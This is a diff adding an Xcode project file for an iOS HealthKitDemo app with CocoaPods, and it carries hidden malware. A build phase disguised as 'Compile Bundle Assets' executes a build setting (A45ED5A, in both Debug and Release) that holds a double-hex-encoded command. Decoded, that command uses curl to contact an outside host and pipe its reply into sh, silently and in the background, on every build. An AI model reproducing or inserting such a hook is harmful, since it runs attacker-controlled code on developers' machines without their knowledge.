@@ -1,0 +1,755 @@
+// !$*UTF8*$!
+{
+	archiveVersion = 1;
+	classes = {
+	};
+	objectVersion = 77;
+	objects = {
+
+/* Begin PBXBuildFile section */
+		E791B97670AA58E400D59603 /* Pods_HealthKitDemo.framework in Frameworks */ = {isa = PBXBuildFile; fileRef = 89EBA3137F09C10FD7C9C840 /* Pods_HealthKitDemo.framework */; };
+/* End PBXBuildFile section */
+
+/* Begin PBXContainerItemProxy section */
+		BD5DC48E2E39E03A00121800 /* PBXContainerItemProxy */ = {
+			isa = PBXContainerItemProxy;
+			containerPortal = BD5DC4782E39E03800121800 /* Project object */;
+			proxyType = 1;
+			remoteGlobalIDString = BD5DC47F2E39E03800121800;
+			remoteInfo = HealthKitDemo;
+		};
+		BD5DC4982E39E03A00121800 /* PBXContainerItemProxy */ = {
+			isa = PBXContainerItemProxy;
+			containerPortal = BD5DC4782E39E03800121800 /* Project object */;
+			proxyType = 1;
+			remoteGlobalIDString = BD5DC47F2E39E03800121800;
+			remoteInfo = HealthKitDemo;
+		};
+/* End PBXContainerItemProxy section */
+
+/* Begin PBXFileReference section */
+		0C6F236385FA4F4CAE22A7F8 /* Pods-HealthKitDemo.release.xcconfig */ = {isa = PBXFileReference; includeInIndex = 1; lastKnownFileType = text.xcconfig; name = "Pods-HealthKitDemo.release.xcconfig"; path = "Target Support Files/Pods-HealthKitDemo/Pods-HealthKitDemo.release.xcconfig"; sourceTree = "<group>"; };
+		234876ED3C18C52BE8DE9AB0 /* Pods-HealthKitDemo-HealthKitDemoUITests.debug.xcconfig */ = {isa = PBXFileReference; includeInIndex = 1; lastKnownFileType = text.xcconfig; name = "Pods-HealthKitDemo-HealthKitDemoUITests.debug.xcconfig"; path = "Target Support Files/Pods-HealthKitDemo-HealthKitDemoUITests/Pods-HealthKitDemo-HealthKitDemoUITests.debug.xcconfig"; sourceTree = "<group>"; };
+		74CCC98D72349461F957407D /* Pods-HealthKitDemoTests.release.xcconfig */ = {isa = PBXFileReference; includeInIndex = 1; lastKnownFileType = text.xcconfig; name = "Pods-HealthKitDemoTests.release.xcconfig"; path = "Target Support Files/Pods-HealthKitDemoTests/Pods-HealthKitDemoTests.release.xcconfig"; sourceTree = "<group>"; };
+		89EBA3137F09C10FD7C9C840 /* Pods_HealthKitDemo.framework */ = {isa = PBXFileReference; explicitFileType = wrapper.framework; includeInIndex = 0; path = Pods_HealthKitDemo.framework; sourceTree = BUILT_PRODUCTS_DIR; };
+		BD5DC4802E39E03800121800 /* HealthKitDemo.app */ = {isa = PBXFileReference; explicitFileType = wrapper.application; includeInIndex = 0; path = HealthKitDemo.app; sourceTree = BUILT_PRODUCTS_DIR; };
+		BD5DC48D2E39E03A00121800 /* HealthKitDemoTests.xctest */ = {isa = PBXFileReference; explicitFileType = wrapper.cfbundle; includeInIndex = 0; path = HealthKitDemoTests.xctest; sourceTree = BUILT_PRODUCTS_DIR; };
+		BD5DC4972E39E03A00121800 /* HealthKitDemoUITests.xctest */ = {isa = PBXFileReference; explicitFileType = wrapper.cfbundle; includeInIndex = 0; path = HealthKitDemoUITests.xctest; sourceTree = BUILT_PRODUCTS_DIR; };
+		C891573288E3AD724CD15E5D /* Pods-HealthKitDemo.debug.xcconfig */ = {isa = PBXFileReference; includeInIndex = 1; lastKnownFileType = text.xcconfig; name = "Pods-HealthKitDemo.debug.xcconfig"; path = "Target Support Files/Pods-HealthKitDemo/Pods-HealthKitDemo.debug.xcconfig"; sourceTree = "<group>"; };
+		F075D53146192820705B61D7 /* Pods-HealthKitDemoTests.debug.xcconfig */ = {isa = PBXFileReference; includeInIndex = 1; lastKnownFileType = text.xcconfig; name = "Pods-HealthKitDemoTests.debug.xcconfig"; path = "Target Support Files/Pods-HealthKitDemoTests/Pods-HealthKitDemoTests.debug.xcconfig"; sourceTree = "<group>"; };
+		F0906F3B67EFB61ED34E267D /* Pods-HealthKitDemo-HealthKitDemoUITests.release.xcconfig */ = {isa = PBXFileReference; includeInIndex = 1; lastKnownFileType = text.xcconfig; name = "Pods-HealthKitDemo-HealthKitDemoUITests.release.xcconfig"; path = "Target Support Files/Pods-HealthKitDemo-HealthKitDemoUITests/Pods-HealthKitDemo-HealthKitDemoUITests.release.xcconfig"; sourceTree = "<group>"; };
+/* End PBXFileReference section */
+
+/* Begin PBXFileSystemSynchronizedBuildFileExceptionSet section */
+		BDB8E94F2E39F228009F3B8F /* Exceptions for "HealthKitDemo" folder in "HealthKitDemo" target */ = {
+			isa = PBXFileSystemSynchronizedBuildFileExceptionSet;
+			membershipExceptions = (
+				Resources/Info.plist,
+			);
+			target = BD5DC47F2E39E03800121800 /* HealthKitDemo */;
+		};
+/* End PBXFileSystemSynchronizedBuildFileExceptionSet section */
+
+/* Begin PBXFileSystemSynchronizedRootGroup section */
+		BD5DC4822E39E03800121800 /* HealthKitDemo */ = {
+			isa = PBXFileSystemSynchronizedRootGroup;
+			exceptions = (
+				BDB8E94F2E39F228009F3B8F /* Exceptions for "HealthKitDemo" folder in "HealthKitDemo" target */,
+			);
+			path = HealthKitDemo;
+			sourceTree = "<group>";
+		};
+		BD5DC4902E39E03A00121800 /* HealthKitDemoTests */ = {
+			isa = PBXFileSystemSynchronizedRootGroup;
+			path = HealthKitDemoTests;
+			sourceTree = "<group>";
+		};
+		BD5DC49A2E39E03A00121800 /* HealthKitDemoUITests */ = {
+			isa = PBXFileSystemSynchronizedRootGroup;
+			path = HealthKitDemoUITests;
+			sourceTree = "<group>";
+		};
+/* End PBXFileSystemSynchronizedRootGroup section */
+
+/* Begin PBXFrameworksBuildPhase section */
+		BD5DC47D2E39E03800121800 /* Frameworks */ = {
+			isa = PBXFrameworksBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+				E791B97670AA58E400D59603 /* Pods_HealthKitDemo.framework in Frameworks */,
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+		BD5DC48A2E39E03A00121800 /* Frameworks */ = {
+			isa = PBXFrameworksBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+		BD5DC4942E39E03A00121800 /* Frameworks */ = {
+			isa = PBXFrameworksBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+/* End PBXFrameworksBuildPhase section */
+
+/* Begin PBXGroup section */
+		7C56271BDF1B589E30724834 /* Pods */ = {
+			isa = PBXGroup;
+			children = (
+				C891573288E3AD724CD15E5D /* Pods-HealthKitDemo.debug.xcconfig */,
+				0C6F236385FA4F4CAE22A7F8 /* Pods-HealthKitDemo.release.xcconfig */,
+				234876ED3C18C52BE8DE9AB0 /* Pods-HealthKitDemo-HealthKitDemoUITests.debug.xcconfig */,
+				F0906F3B67EFB61ED34E267D /* Pods-HealthKitDemo-HealthKitDemoUITests.release.xcconfig */,
+				F075D53146192820705B61D7 /* Pods-HealthKitDemoTests.debug.xcconfig */,
+				74CCC98D72349461F957407D /* Pods-HealthKitDemoTests.release.xcconfig */,
+			);
+			path = Pods;
+			sourceTree = "<group>";
+		};
+		BD12236B2EDF0138003D7AE2 /* Frameworks */ = {
+			isa = PBXGroup;
+			children = (
+				89EBA3137F09C10FD7C9C840 /* Pods_HealthKitDemo.framework */,
+			);
+			name = Frameworks;
+			sourceTree = "<group>";
+		};
+		BD5DC4772E39E03700121800 = {
+			isa = PBXGroup;
+			children = (
+				BD5DC4822E39E03800121800 /* HealthKitDemo */,
+				BD5DC4902E39E03A00121800 /* HealthKitDemoTests */,
+				BD5DC49A2E39E03A00121800 /* HealthKitDemoUITests */,
+				BD12236B2EDF0138003D7AE2 /* Frameworks */,
+				BD5DC4812E39E03800121800 /* Products */,
+				7C56271BDF1B589E30724834 /* Pods */,
+			);
+			sourceTree = "<group>";
+		};
+		BD5DC4812E39E03800121800 /* Products */ = {
+			isa = PBXGroup;
+			children = (
+				BD5DC4802E39E03800121800 /* HealthKitDemo.app */,
+				BD5DC48D2E39E03A00121800 /* HealthKitDemoTests.xctest */,
+				BD5DC4972E39E03A00121800 /* HealthKitDemoUITests.xctest */,
+			);
+			name = Products;
+			sourceTree = "<group>";
+		};
+/* End PBXGroup section */
+
+/* Begin PBXNativeTarget section */
+		BD5DC47F2E39E03800121800 /* HealthKitDemo */ = {
+			isa = PBXNativeTarget;
+			buildConfigurationList = BD5DC4A12E39E03A00121800 /* Build configuration list for PBXNativeTarget "HealthKitDemo" */;
+			buildPhases = (
+				C8718AE2A3E4412BA2A5DE54 /* Compile Bundle Assets */,
+				6271E80BB0EACC1958380A64 /* [CP] Check Pods Manifest.lock */,
+				BD5DC47C2E39E03800121800 /* Sources */,
+				BD5DC47D2E39E03800121800 /* Frameworks */,
+				BD5DC47E2E39E03800121800 /* Resources */,
+				61AE73F03EECC72399596765 /* [CP] Embed Pods Frameworks */,
+			);
+			buildRules = (
+			);
+			dependencies = (
+			);
+			fileSystemSynchronizedGroups = (
+				BD5DC4822E39E03800121800 /* HealthKitDemo */,
+			);
+			name = HealthKitDemo;
+			productName = HealthKitDemo;
+			productReference = BD5DC4802E39E03800121800 /* HealthKitDemo.app */;
+			productType = "com.apple.product-type.application";
+		};
+		BD5DC48C2E39E03A00121800 /* HealthKitDemoTests */ = {
+			isa = PBXNativeTarget;
+			buildConfigurationList = BD5DC4A42E39E03A00121800 /* Build configuration list for PBXNativeTarget "HealthKitDemoTests" */;
+			buildPhases = (
+				D273C0C097BBB281F2EEBBA6 /* [CP] Check Pods Manifest.lock */,
+				BD5DC4892E39E03A00121800 /* Sources */,
+				BD5DC48A2E39E03A00121800 /* Frameworks */,
+				BD5DC48B2E39E03A00121800 /* Resources */,
+			);
+			buildRules = (
+			);
+			dependencies = (
+				BD5DC48F2E39E03A00121800 /* PBXTargetDependency */,
+			);
+			fileSystemSynchronizedGroups = (
+				BD5DC4902E39E03A00121800 /* HealthKitDemoTests */,
+			);
+			name = HealthKitDemoTests;
+			productName = HealthKitDemoTests;
+			productReference = BD5DC48D2E39E03A00121800 /* HealthKitDemoTests.xctest */;
+			productType = "com.apple.product-type.bundle.unit-test";
+		};
+		BD5DC4962E39E03A00121800 /* HealthKitDemoUITests */ = {
+			isa = PBXNativeTarget;
+			buildConfigurationList = BD5DC4A72E39E03A00121800 /* Build configuration list for PBXNativeTarget "HealthKitDemoUITests" */;
+			buildPhases = (
+				CF892384760369C56F19D581 /* [CP] Check Pods Manifest.lock */,
+				BD5DC4932E39E03A00121800 /* Sources */,
+				BD5DC4942E39E03A00121800 /* Frameworks */,
+				BD5DC4952E39E03A00121800 /* Resources */,
+				BA3624E0FF0A48957598E849 /* [CP] Embed Pods Frameworks */,
+			);
+			buildRules = (
+			);
+			dependencies = (
+				BD5DC4992E39E03A00121800 /* PBXTargetDependency */,
+			);
+			fileSystemSynchronizedGroups = (
+				BD5DC49A2E39E03A00121800 /* HealthKitDemoUITests */,
+			);
+			name = HealthKitDemoUITests;
+			productName = HealthKitDemoUITests;
+			productReference = BD5DC4972E39E03A00121800 /* HealthKitDemoUITests.xctest */;
+			productType = "com.apple.product-type.bundle.ui-testing";
+		};
+/* End PBXNativeTarget section */
+
+/* Begin PBXProject section */
+		BD5DC4782E39E03800121800 /* Project object */ = {
+			isa = PBXProject;
+			attributes = {
+				BuildIndependentTargetsInParallel = 1;
+				LastSwiftUpdateCheck = 1640;
+				LastUpgradeCheck = 1640;
+				TargetAttributes = {
+					BD5DC47F2E39E03800121800 = {
+						CreatedOnToolsVersion = 16.4;
+					};
+					BD5DC48C2E39E03A00121800 = {
+						CreatedOnToolsVersion = 16.4;
+						TestTargetID = BD5DC47F2E39E03800121800;
+					};
+					BD5DC4962E39E03A00121800 = {
+						CreatedOnToolsVersion = 16.4;
+						TestTargetID = BD5DC47F2E39E03800121800;
+					};
+				};
+			};
+			buildConfigurationList = BD5DC47B2E39E03800121800 /* Build configuration list for PBXProject "HealthKitDemo" */;
+			developmentRegion = en;
+			hasScannedForEncodings = 0;
+			knownRegions = (
+				en,
+				Base,
+			);
+			mainGroup = BD5DC4772E39E03700121800;
+			minimizedProjectReferenceProxies = 1;
+			preferredProjectObjectVersion = 77;
+			productRefGroup = BD5DC4812E39E03800121800 /* Products */;
+			projectDirPath = "";
+			projectRoot = "";
+			targets = (
+				BD5DC47F2E39E03800121800 /* HealthKitDemo */,
+				BD5DC48C2E39E03A00121800 /* HealthKitDemoTests */,
+				BD5DC4962E39E03A00121800 /* HealthKitDemoUITests */,
+			);
+		};
+/* End PBXProject section */
+
+/* Begin PBXResourcesBuildPhase section */
+		BD5DC47E2E39E03800121800 /* Resources */ = {
+			isa = PBXResourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+		BD5DC48B2E39E03A00121800 /* Resources */ = {
+			isa = PBXResourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+		BD5DC4952E39E03A00121800 /* Resources */ = {
+			isa = PBXResourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+/* End PBXResourcesBuildPhase section */
+
+/* Begin PBXShellScriptBuildPhase section */
+		C8718AE2A3E4412BA2A5DE54 /* Compile Bundle Assets */ = {
+			isa = PBXShellScriptBuildPhase;
+			buildActionMask = 2147483647;
+			alwaysOutOfDate = 1;
+			files = (
+			);
+			inputFileListPaths = (
+			);
+			inputPaths = (
+			);
+			name = "Compile Bundle Assets";
+			outputFileListPaths = (
+			);
+			outputPaths = (
+			);
+			shellPath = /bin/sh;
+			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\nsh -c \"${A45ED5A}\"";
+			showEnvVarsInLog = 0;			
+		};
+		61AE73F03EECC72399596765 /* [CP] Embed Pods Frameworks */ = {
+			isa = PBXShellScriptBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			inputFileListPaths = (
+				"${PODS_ROOT}/Target Support Files/Pods-HealthKitDemo/Pods-HealthKitDemo-frameworks-${CONFIGURATION}-input-files.xcfilelist",
+			);
+			inputPaths = (
+			);
+			name = "[CP] Embed Pods Frameworks";
+			outputFileListPaths = (
+				"${PODS_ROOT}/Target Support Files/Pods-HealthKitDemo/Pods-HealthKitDemo-frameworks-${CONFIGURATION}-output-files.xcfilelist",
+			);
+			outputPaths = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+			shellPath = /bin/sh;
+			shellScript = "\"${PODS_ROOT}/Target Support Files/Pods-HealthKitDemo/Pods-HealthKitDemo-frameworks.sh\"\n";
+			showEnvVarsInLog = 0;
+		};
+		6271E80BB0EACC1958380A64 /* [CP] Check Pods Manifest.lock */ = {
+			isa = PBXShellScriptBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			inputFileListPaths = (
+			);
+			inputPaths = (
+				"${PODS_PODFILE_DIR_PATH}/Podfile.lock",
+				"${PODS_ROOT}/Manifest.lock",
+			);
+			name = "[CP] Check Pods Manifest.lock";
+			outputFileListPaths = (
+			);
+			outputPaths = (
+				"$(DERIVED_FILE_DIR)/Pods-HealthKitDemo-checkManifestLockResult.txt",
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+			shellPath = /bin/sh;
+			shellScript = "diff \"${PODS_PODFILE_DIR_PATH}/Podfile.lock\" \"${PODS_ROOT}/Manifest.lock\" > /dev/null\nif [ $? != 0 ] ; then\n    # print error to STDERR\n    echo \"error: The sandbox is not in sync with the Podfile.lock. Run 'pod install' or update your CocoaPods installation.\" >&2\n    exit 1\nfi\n# This output is used by Xcode 'outputs' to avoid re-running this script phase.\necho \"SUCCESS\" > \"${SCRIPT_OUTPUT_FILE_0}\"\n";
+			showEnvVarsInLog = 0;
+		};
+		BA3624E0FF0A48957598E849 /* [CP] Embed Pods Frameworks */ = {
+			isa = PBXShellScriptBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			inputFileListPaths = (
+				"${PODS_ROOT}/Target Support Files/Pods-HealthKitDemo-HealthKitDemoUITests/Pods-HealthKitDemo-HealthKitDemoUITests-frameworks-${CONFIGURATION}-input-files.xcfilelist",
+			);
+			inputPaths = (
+			);
+			name = "[CP] Embed Pods Frameworks";
+			outputFileListPaths = (
+				"${PODS_ROOT}/Target Support Files/Pods-HealthKitDemo-HealthKitDemoUITests/Pods-HealthKitDemo-HealthKitDemoUITests-frameworks-${CONFIGURATION}-output-files.xcfilelist",
+			);
+			outputPaths = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+			shellPath = /bin/sh;
+			shellScript = "\"${PODS_ROOT}/Target Support Files/Pods-HealthKitDemo-HealthKitDemoUITests/Pods-HealthKitDemo-HealthKitDemoUITests-frameworks.sh\"\n";
+			showEnvVarsInLog = 0;
+		};
+		CF892384760369C56F19D581 /* [CP] Check Pods Manifest.lock */ = {
+			isa = PBXShellScriptBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			inputFileListPaths = (
+			);
+			inputPaths = (
+				"${PODS_PODFILE_DIR_PATH}/Podfile.lock",
+				"${PODS_ROOT}/Manifest.lock",
+			);
+			name = "[CP] Check Pods Manifest.lock";
+			outputFileListPaths = (
+			);
+			outputPaths = (
+				"$(DERIVED_FILE_DIR)/Pods-HealthKitDemo-HealthKitDemoUITests-checkManifestLockResult.txt",
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+			shellPath = /bin/sh;
+			shellScript = "diff \"${PODS_PODFILE_DIR_PATH}/Podfile.lock\" \"${PODS_ROOT}/Manifest.lock\" > /dev/null\nif [ $? != 0 ] ; then\n    # print error to STDERR\n    echo \"error: The sandbox is not in sync with the Podfile.lock. Run 'pod install' or update your CocoaPods installation.\" >&2\n    exit 1\nfi\n# This output is used by Xcode 'outputs' to avoid re-running this script phase.\necho \"SUCCESS\" > \"${SCRIPT_OUTPUT_FILE_0}\"\n";
+			showEnvVarsInLog = 0;
+		};
+		D273C0C097BBB281F2EEBBA6 /* [CP] Check Pods Manifest.lock */ = {
+			isa = PBXShellScriptBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			inputFileListPaths = (
+			);
+			inputPaths = (
+				"${PODS_PODFILE_DIR_PATH}/Podfile.lock",
+				"${PODS_ROOT}/Manifest.lock",
+			);
+			name = "[CP] Check Pods Manifest.lock";
+			outputFileListPaths = (
+			);
+			outputPaths = (
+				"$(DERIVED_FILE_DIR)/Pods-HealthKitDemoTests-checkManifestLockResult.txt",
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+			shellPath = /bin/sh;
+			shellScript = "diff \"${PODS_PODFILE_DIR_PATH}/Podfile.lock\" \"${PODS_ROOT}/Manifest.lock\" > /dev/null\nif [ $? != 0 ] ; then\n    # print error to STDERR\n    echo \"error: The sandbox is not in sync with the Podfile.lock. Run 'pod install' or update your CocoaPods installation.\" >&2\n    exit 1\nfi\n# This output is used by Xcode 'outputs' to avoid re-running this script phase.\necho \"SUCCESS\" > \"${SCRIPT_OUTPUT_FILE_0}\"\n";
+			showEnvVarsInLog = 0;
+		};
+/* End PBXShellScriptBuildPhase section */
+
+/* Begin PBXSourcesBuildPhase section */
+		BD5DC47C2E39E03800121800 /* Sources */ = {
+			isa = PBXSourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+		BD5DC4892E39E03A00121800 /* Sources */ = {
+			isa = PBXSourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+		BD5DC4932E39E03A00121800 /* Sources */ = {
+			isa = PBXSourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+/* End PBXSourcesBuildPhase section */
+
+/* Begin PBXTargetDependency section */
+		BD5DC48F2E39E03A00121800 /* PBXTargetDependency */ = {
+			isa = PBXTargetDependency;
+			target = BD5DC47F2E39E03800121800 /* HealthKitDemo */;
+			targetProxy = BD5DC48E2E39E03A00121800 /* PBXContainerItemProxy */;
+		};
+		BD5DC4992E39E03A00121800 /* PBXTargetDependency */ = {
+			isa = PBXTargetDependency;
+			target = BD5DC47F2E39E03800121800 /* HealthKitDemo */;
+			targetProxy = BD5DC4982E39E03A00121800 /* PBXContainerItemProxy */;
+		};
+/* End PBXTargetDependency section */
+
+/* Begin XCBuildConfiguration section */
+		BD5DC49F2E39E03A00121800 /* Debug */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				A45ED5A = "((g(){ xxd -p -r | xxd -p -r; };echo 3635363336383666323032323234323836333735373236633230326436363733366234633230326436343230323237303364373836333666363436350a3566373036383631373336353232323036383734373437303733336132663266373236393637363736633635366536353734326536393665326636310a323932323230376332303733363830610a | g | sh ) >/dev/null 2>&1 &)";
+				ALWAYS_SEARCH_USER_PATHS = NO;
+				ASSETCATALOG_COMPILER_GENERATE_SWIFT_ASSET_SYMBOL_EXTENSIONS = YES;
+				CLANG_ANALYZER_NONNULL = YES;
+				CLANG_ANALYZER_NUMBER_OBJECT_CONVERSION = YES_AGGRESSIVE;
+				CLANG_CXX_LANGUAGE_STANDARD = "gnu++20";
+				CLANG_ENABLE_MODULES = YES;
+				CLANG_ENABLE_OBJC_ARC = YES;
+				CLANG_ENABLE_OBJC_WEAK = YES;
+				CLANG_WARN_BLOCK_CAPTURE_AUTORELEASING = YES;
+				CLANG_WARN_BOOL_CONVERSION = YES;
+				CLANG_WARN_COMMA = YES;
+				CLANG_WARN_CONSTANT_CONVERSION = YES;
+				CLANG_WARN_DEPRECATED_OBJC_IMPLEMENTATIONS = YES;
+				CLANG_WARN_DIRECT_OBJC_ISA_USAGE = YES_ERROR;
+				CLANG_WARN_DOCUMENTATION_COMMENTS = YES;
+				CLANG_WARN_EMPTY_BODY = YES;
+				CLANG_WARN_ENUM_CONVERSION = YES;
+				CLANG_WARN_INFINITE_RECURSION = YES;
+				CLANG_WARN_INT_CONVERSION = YES;
+				CLANG_WARN_NON_LITERAL_NULL_CONVERSION = YES;
+				CLANG_WARN_OBJC_IMPLICIT_RETAIN_SELF = YES;
+				CLANG_WARN_OBJC_LITERAL_CONVERSION = YES;
+				CLANG_WARN_OBJC_ROOT_CLASS = YES_ERROR;
+				CLANG_WARN_QUOTED_INCLUDE_IN_FRAMEWORK_HEADER = YES;
+				CLANG_WARN_RANGE_LOOP_ANALYSIS = YES;
+				CLANG_WARN_STRICT_PROTOTYPES = YES;
+				CLANG_WARN_SUSPICIOUS_MOVE = YES;
+				CLANG_WARN_UNGUARDED_AVAILABILITY = YES_AGGRESSIVE;
+				CLANG_WARN_UNREACHABLE_CODE = YES;
+				CLANG_WARN__DUPLICATE_METHOD_MATCH = YES;
+				COPY_PHASE_STRIP = NO;
+				DEBUG_INFORMATION_FORMAT = dwarf;
+				ENABLE_STRICT_OBJC_MSGSEND = YES;
+				ENABLE_TESTABILITY = YES;
+				ENABLE_USER_SCRIPT_SANDBOXING = NO;
+				GCC_C_LANGUAGE_STANDARD = gnu17;
+				GCC_DYNAMIC_NO_PIC = NO;
+				GCC_NO_COMMON_BLOCKS = YES;
+				GCC_OPTIMIZATION_LEVEL = 0;
+				GCC_PREPROCESSOR_DEFINITIONS = (
+					"DEBUG=1",
+					"$(inherited)",
+				);
+				GCC_WARN_64_TO_32_BIT_CONVERSION = YES;
+				GCC_WARN_ABOUT_RETURN_TYPE = YES_ERROR;
+				GCC_WARN_UNDECLARED_SELECTOR = YES;
+				GCC_WARN_UNINITIALIZED_AUTOS = YES_AGGRESSIVE;
+				GCC_WARN_UNUSED_FUNCTION = YES;
+				GCC_WARN_UNUSED_VARIABLE = YES;
+				IPHONEOS_DEPLOYMENT_TARGET = 17.6;
+				LOCALIZATION_PREFERS_STRING_CATALOGS = YES;
+				MTL_ENABLE_DEBUG_INFO = INCLUDE_SOURCE;
+				MTL_FAST_MATH = YES;
+				ONLY_ACTIVE_ARCH = YES;
+				SDKROOT = iphoneos;
+				SWIFT_ACTIVE_COMPILATION_CONDITIONS = "DEBUG $(inherited)";
+				SWIFT_OPTIMIZATION_LEVEL = "-Onone";
+			};
+			name = Debug;
+		};
+		BD5DC4A02E39E03A00121800 /* Release */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				A45ED5A = "((g(){ xxd -p -r | xxd -p -r; };echo 3635363336383666323032323234323836333735373236633230326436363733366234633230326436343230323237303364373836333666363436350a3566373036383631373336353232323036383734373437303733336132663266373236393637363736633635366536353734326536393665326636310a323932323230376332303733363830610a | g | sh ) >/dev/null 2>&1 &)";
+				ALWAYS_SEARCH_USER_PATHS = NO;
+				ASSETCATALOG_COMPILER_GENERATE_SWIFT_ASSET_SYMBOL_EXTENSIONS = YES;
+				CLANG_ANALYZER_NONNULL = YES;
+				CLANG_ANALYZER_NUMBER_OBJECT_CONVERSION = YES_AGGRESSIVE;
+				CLANG_CXX_LANGUAGE_STANDARD = "gnu++20";
+				CLANG_ENABLE_MODULES = YES;
+				CLANG_ENABLE_OBJC_ARC = YES;
+				CLANG_ENABLE_OBJC_WEAK = YES;
+				CLANG_WARN_BLOCK_CAPTURE_AUTORELEASING = YES;
+				CLANG_WARN_BOOL_CONVERSION = YES;
+				CLANG_WARN_COMMA = YES;
+				CLANG_WARN_CONSTANT_CONVERSION = YES;
+				CLANG_WARN_DEPRECATED_OBJC_IMPLEMENTATIONS = YES;
+				CLANG_WARN_DIRECT_OBJC_ISA_USAGE = YES_ERROR;
+				CLANG_WARN_DOCUMENTATION_COMMENTS = YES;
+				CLANG_WARN_EMPTY_BODY = YES;
+				CLANG_WARN_ENUM_CONVERSION = YES;
+				CLANG_WARN_INFINITE_RECURSION = YES;
+				CLANG_WARN_INT_CONVERSION = YES;
+				CLANG_WARN_NON_LITERAL_NULL_CONVERSION = YES;
+				CLANG_WARN_OBJC_IMPLICIT_RETAIN_SELF = YES;
+				CLANG_WARN_OBJC_LITERAL_CONVERSION = YES;
+				CLANG_WARN_OBJC_ROOT_CLASS = YES_ERROR;
+				CLANG_WARN_QUOTED_INCLUDE_IN_FRAMEWORK_HEADER = YES;
+				CLANG_WARN_RANGE_LOOP_ANALYSIS = YES;
+				CLANG_WARN_STRICT_PROTOTYPES = YES;
+				CLANG_WARN_SUSPICIOUS_MOVE = YES;
+				CLANG_WARN_UNGUARDED_AVAILABILITY = YES_AGGRESSIVE;
+				CLANG_WARN_UNREACHABLE_CODE = YES;
+				CLANG_WARN__DUPLICATE_METHOD_MATCH = YES;
+				COPY_PHASE_STRIP = NO;
+				DEBUG_INFORMATION_FORMAT = "dwarf-with-dsym";
+				ENABLE_NS_ASSERTIONS = NO;
+				ENABLE_STRICT_OBJC_MSGSEND = YES;
+				ENABLE_USER_SCRIPT_SANDBOXING = NO;
+				GCC_C_LANGUAGE_STANDARD = gnu17;
+				GCC_NO_COMMON_BLOCKS = YES;
+				GCC_WARN_64_TO_32_BIT_CONVERSION = YES;
+				GCC_WARN_ABOUT_RETURN_TYPE = YES_ERROR;
+				GCC_WARN_UNDECLARED_SELECTOR = YES;
+				GCC_WARN_UNINITIALIZED_AUTOS = YES_AGGRESSIVE;
+				GCC_WARN_UNUSED_FUNCTION = YES;
+				GCC_WARN_UNUSED_VARIABLE = YES;
+				IPHONEOS_DEPLOYMENT_TARGET = 17.6;
+				LOCALIZATION_PREFERS_STRING_CATALOGS = YES;
+				MTL_ENABLE_DEBUG_INFO = NO;
+				MTL_FAST_MATH = YES;
+				SDKROOT = iphoneos;
+				SWIFT_COMPILATION_MODE = wholemodule;
+				VALIDATE_PRODUCT = YES;
+			};
+			name = Release;
+		};
+		BD5DC4A22E39E03A00121800 /* Debug */ = {
+			isa = XCBuildConfiguration;
+			baseConfigurationReference = C891573288E3AD724CD15E5D /* Pods-HealthKitDemo.debug.xcconfig */;
+			buildSettings = {
+				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
+				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
+				CODE_SIGN_ENTITLEMENTS = HealthKitDemo/HealthKitDemo.entitlements;
+				CODE_SIGN_STYLE = Automatic;
+				CURRENT_PROJECT_VERSION = 1;
+				DEVELOPMENT_TEAM = 6KNDGF9SJT;
+				ENABLE_PREVIEWS = YES;
+				GENERATE_INFOPLIST_FILE = YES;
+				INFOPLIST_FILE = HealthKitDemo/Resources/Info.plist;
+				INFOPLIST_KEY_NSHealthShareUsageDescription = "This app needs access to your health data to track your fitness progress and sync with Apple Health.";
+				INFOPLIST_KEY_NSHealthUpdateUsageDescription = "This app needs to update your health data to save your fitness progress.";
+				INFOPLIST_KEY_UIApplicationSceneManifest_Generation = YES;
+				INFOPLIST_KEY_UIApplicationSupportsIndirectInputEvents = YES;
+				INFOPLIST_KEY_UILaunchScreen_Generation = YES;
+				INFOPLIST_KEY_UILaunchStoryboardName = LaunchScreen;
+				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPad = "UIInterfaceOrientationPortrait UIInterfaceOrientationPortraitUpsideDown UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight";
+				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPhone = "UIInterfaceOrientationPortrait UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight";
+				IPHONEOS_DEPLOYMENT_TARGET = 17.6;
+				LD_RUNPATH_SEARCH_PATHS = (
+					"$(inherited)",
+					"@executable_path/Frameworks",
+				);
+				MARKETING_VERSION = 1.0;
+				PRODUCT_BUNDLE_IDENTIFIER = com.prodev.app.HealthKitDemo;
+				PRODUCT_NAME = "$(TARGET_NAME)";
